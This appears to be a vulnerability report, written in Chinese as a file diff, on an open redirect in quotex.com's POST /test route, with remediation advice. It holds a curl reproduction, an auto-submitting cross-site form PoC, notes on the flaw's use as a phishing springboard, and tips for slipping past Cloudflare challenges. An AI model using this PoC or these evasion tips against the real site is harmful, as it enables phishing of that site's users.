@@ -1,0 +1,59 @@
+# quotex.com POST /test —— 按 Referer 回跳的开放重定向（匿名 + CSRF 豁免）
+
+## 1. 前置条件
+- 目标可达：https://quotex.com（Cloudflare 前置；/test 路由不被挑战）。
+- 无需账号、无需会话、无需 CSRF token —— 该路由在 Laravel `VerifyCsrfToken` 的豁免名单里，
+  无 token 的跨站 POST 返回 302 而不是 419。
+- 受害者只需访问验证者页面，页面自动提交一个 `method=POST` 的表单到
+  `https://quotex.com/test`，浏览器会自动带 `Referer: https://attacker.example/...`。
+
+## 2. 最小复现（一条即成立）
+```bash
+curl -sS -D - -o /dev/null 'https://quotex.com/test' \
+  -X POST \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  -H 'Referer: https://evil.example/x' \
+  --data ''
+```
+期望：
+```http
+HTTP/1.1 302
+Location: https://evil.example/x
+Content-Type: text/html; charset=utf-8
+
+<!DOCTYPE html>...<meta http-equiv="refresh" content="0;url='https://evil.example/x'" />...
+```
+（响应体是 Laravel 的 redirect 页，约 695B；Location 才是判据。）
+
+## 3. 对照实验（必须做，否则可能是固定跳转）
+| # | 请求差异 | 期望结果 | 证明什么 |
+|---|----------|----------|----------|
+| ① | `Referer: https://quotex.com/en/balance/` | `302 Location: https://quotex.com/en/balance/` | Location 由 Referer 决定 |
+| ② | 全新无 cookie 会话，不带 Referer | `302 Location: https://quotex.com/test` | 兜底为当前 URL，确认是 `redirect()->back()` |
+| ③ | 外部 URL 带 query：`https://attacker.example/a?b=1&c=2` | `302 Location: https://attacker.example/a?b=1&c=2` | query 原样保留 |
+| ④ | 完全不发 CSRF token / 匿名会话 | `302`（不是 `419`） | 该路由 CSRF 豁免，跨站 POST 可用 |
+| ⑤ | `Referer: javascript:alert(1)` | `403`（Cloudflare） | 只允许 http(s) scheme |
+
+## 4. 浏览器侧 PoC（跨站）
+```html
+<form id="f" method="POST" action="https://quotex.com/test"></form>
+<script>document.getElementById('f').submit();</script>
+```
+访问者被 302 送到 `Referer` 所指的外站（需在真实浏览器里观察，curl 只证明服务端逻辑）。
+
+## 5. 价值与限制
+- 价值：钓鱼/凭据采集跳板；可绕过只校验"跳转域名在白名单里"的前置逻辑（跳转目标仍会被写成外站）。
+- 限制：响应体中 meta refresh / href 里的 URL 已 HTML 转义（`'`→`&#039;`、`"`→`&quot;`、`<`→`&lt;`），
+  没有 HTML 注入/反射 XSS；`javascript:` 被 CF WAF 拦；不读数据、不改余额，低危。
+
+## 6. 常见失败原因
+- **用 GET/HEAD 测**：不触发 `redirect()->back()`，看到 200/404 就误判"不存在"。
+- **只测同源 Referer**：Location 同源，看不出开放。
+- **浏览器不发 Referer**（`referrerpolicy=no-referrer`、隐私模式、HTTPS→HTTP 降级）：
+  服务端回退到当前 URL，结论应为"不成立"。
+- **被 CF 挑战**：换 `curl_cffi impersonate=safari17_0` 或固定 CF 边缘 IP 直连。
+- **把 200 当成功**：判据只看 302 + Location，正文是 redirect 页属正常。
+
+## 7. 修复建议
+`redirect()->back()` 不要信任 Referer：改为固定路由或只允许站内相对路径；
+如需外部跳转，用显式白名单参数并校验 host，同时保留该路由的 CSRF 保护。
